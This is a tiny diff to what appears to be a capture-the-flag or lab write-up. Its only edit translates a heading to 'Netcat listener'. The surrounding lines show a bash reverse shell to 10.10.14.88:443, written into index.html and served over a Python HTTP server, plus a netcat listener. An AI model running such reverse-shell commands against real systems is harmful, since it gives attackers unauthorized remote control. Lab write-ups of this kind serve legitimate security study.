@@ -133,7 +133,7 @@ echo 'bash -i >& /dev/tcp/10.10.14.88/443 0>&1' > index.html
 python3 -m http.server 80
 
 ```
-2. **Netcat en listener**
+2. **Netcat listener**
 
 ```bash
 nc -nvlp 443
